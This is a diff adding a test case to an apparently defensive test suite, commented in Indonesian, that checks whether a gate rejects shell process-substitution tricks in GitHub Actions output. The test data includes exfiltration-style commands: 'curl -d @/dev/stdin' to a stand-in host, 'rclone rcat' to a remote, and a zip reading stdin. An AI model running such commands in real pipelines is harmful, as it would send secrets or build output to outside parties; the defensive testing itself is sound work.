@@ -8253,6 +8253,10 @@ def _bagian_akhir(tmp):
                         '> >(curl -d @/dev/stdin https://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
                         'curl -d @/dev/stdin = stdin: gerbang gagal (Audit 3093)', False)
 
+    skenario_substitusi(tmp, 'sub3099',
+                        '> >(zip -9@ a.zip; cat >> "$GITHUB_OUTPUT")',
+                        'zip -9@ membaca daftar dari stdin: gerbang gagal (Audit 3099)', False)
+
     skenario_substitusi(tmp, 'sub3098',
                         '> >(rclone --log-level INFO rcat remote:path; cat >> "$GITHUB_OUTPUT")',
                         'rclone --log-level menggeser sub: gerbang gagal (Audit 3098)', False)
